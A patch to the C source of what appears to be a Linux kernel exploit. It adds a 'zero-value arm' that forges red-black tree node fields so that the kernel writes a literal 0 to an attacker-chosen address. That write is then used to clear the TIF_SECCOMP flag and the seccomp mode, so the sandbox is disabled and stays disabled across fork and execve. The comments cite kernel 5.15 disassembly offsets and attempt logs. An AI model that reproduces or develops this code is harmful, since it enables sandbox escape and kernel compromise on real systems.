@@ -1,0 +1,103 @@
+--- a/src/core/util.c
++++ b/src/core/util.c
+@@ -307,6 +307,14 @@
+ uintptr_t fake_parent;
+ uintptr_t fake_right;
+ uintptr_t g_fake_right_override;
++/* W3's zero store.  The upstream arm computes *(rb_left) = rb_parent_color, so
++ * the DATA and the RELINK PARENT are the same word -- which is why a zero value
++ * could never use it: parent would be 0.  That identity is an accident of the
++ * layout, not a requirement: with rb_parent_color = 0 and rb_right = 0 the store
++ * is *(target) = 0 and the relink takes the root branch (parent == NULL ->
++ * *(root) = rb_right = 0), which is exactly the correct 'I was the only waiter,
++ * empty the tree' result. */
++int g_zero_arm;
+ uintptr_t fake_dst;   /* rb_left of the forged node: the write destination */
+ uintptr_t fake_left;
+ uintptr_t fake_fops;
+@@ -1672,6 +1680,9 @@
+       pr_info("  pi_tree    = {pc=%016zx right=0 left=%016zx} -> 0x...7c4 "
+               "*(target)=value  [upstream shape]\n",
+               (size_t)write_right, (size_t)pselect_custom_target);
++    } else if (g_zero_arm && pselect_custom_target) {
++      pr_info("  pi_tree    = {pc=0 right=0 left=%016zx} -> 0x...7c4 "
++              "*(target)=0  [zero arm]\n", (size_t)pselect_custom_target);
+     } else {
+       pr_info("  pi_tree    = {pc=%016zx right=%016zx left=%016zx} -> "
+               "0x...798 *(target)=value  [perongh shape]\n",
+@@ -1781,6 +1792,22 @@
+               put64(p, S_W0 + 0x18, write_right); /* pi_tree.rb_parent_color */
+               put64(p, S_W0 + 0x20, 0);           /* pi_tree.rb_right */
+               put64(p, S_W0 + 0x28, write_dst);   /* pi_tree.rb_left = target */
++            } else if (g_zero_arm && pselect_custom_target) {
++              /* ZERO-VALUE UPSTREAM ARM (W3 only).  {pc=0 right=0 left=target}
++               * -> rb_left != 0, rb_right == 0 -> the 0x...7c4 arm:/n               *      str x10, [x9]        =>  *(target) = pc = 0
++               * and the relink sees parent = pc & ~3 == 0, so it takes the
++               * root branch and writes rb_right (0) into root->rb_node -- the
++               * correct 'tree is now empty' result, with no store to an
++               * address we do not already own.  This is the only arrangement
++               * that can put a literal 0 at target; the PeronGH leaf arm
++               * below reaches the same address through rb_parent_color + 8
++               * but never landed in practice (W3 'Write 3' never printed).
++               * NOTE: the destination is pselect_custom_target, NOT fake_dst:/n               * fake_dst is only set on the pselect carrier, so gating on it
++               * silently fell back to shape A on the mcast route (a29 logged
++               * 'mcast shape=A ... right=0 left=0' for this very write). */
++              put64(p, S_W0 + 0x18, 0);                /* rb_parent_color = 0 */
++              put64(p, S_W0 + 0x20, 0);                /* rb_right = 0 */
++              put64(p, S_W0 + 0x28, pselect_custom_target); /* rb_left = target */
+             } else {
+               /* PeronGH's arrangement, used by the Write-1-only build: pc =
+                * target-8, right = value, left = 0.  rb_left == 0 keeps the node on
+--- a/src/core/common.h
++++ b/src/core/common.h
+@@ -236,6 +236,8 @@
+  * role-swapped W2 where the ADDRESS goes in fake_right and the DATA in
+  * pselect_custom_target -- see rb_erase arm A in the 5.15 disassembly). */
+ extern uintptr_t g_fake_right_override;
++/* W3 zero-value arm: ship {pc=0,right=0,left=target} so a literal 0 can land */
++extern int g_zero_arm;
+ extern uintptr_t fake_dst;  /* forged node->rb_left: where the write lands */
+ extern uintptr_t fake_left;
+ extern uintptr_t fake_fops;
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -5858,19 +5858,33 @@
+          * fresh set. */
+         gl_build_owner_pool();
+       }
+-      int routed = do_one_write(flags_target, "W3: TIF_SECCOMP", 1, 1);
+-      if (!routed) {
+-        pr_warning("W3 attempt %d route failed; backing off\n", attempt);
+-        usleep(100000);
+-        continue;
++      int routed = 1;
++      if (!w3_mode_only) {
++        /* The flag write spends the stage's first page and first walk of every
++         * attempt, and the mode store then finds no page left (a2x measured
++         * exactly that).  W3_MODE_ONLY used to print 'skipped' and write it
++         * anyway; it now really skips, because mode == DISABLED is inherited
++         * across fork/execve and suffices on its own. */
++        routed = do_one_write(flags_target, "W3: TIF_SECCOMP", 1, 1);
++        if (!routed) {
++          pr_warning("W3 attempt %d route failed; backing off\n", attempt);
++          usleep(100000);
++          continue;
++        }
++        usleep(50000);
+       }
+-      usleep(50000);
+       /* The override is scoped to this one call (see the note above); the W2
+        * role-swap paths also use g_fake_right_override, so do not leak it. */
+       uintptr_t ov_saved = g_fake_right_override;
+       if (w3_mode_value) g_fake_right_override = w3_mode_value;
++      /* A literal 0 needs the zero arm: {pc=0, right=0, left=target} reaches
++       * the 0x...7c4 store (*(target) = pc = 0) and its relink takes the root
++       * branch.  Scoped to this one call -- W2b's leaf write must keep the
++       * PeronGH shape that has been landing all along. */
++      g_zero_arm = 1;
+       routed = do_one_write(mode_target, "W3: seccomp mode", 1,
+                             w3_mode_value ? 0 : 1);
++      g_zero_arm = 0;
+       g_fake_right_override = ov_saved;
+       if (!routed) {
+         pr_warning("W3 attempt %d mode route failed; backing off\n", attempt);
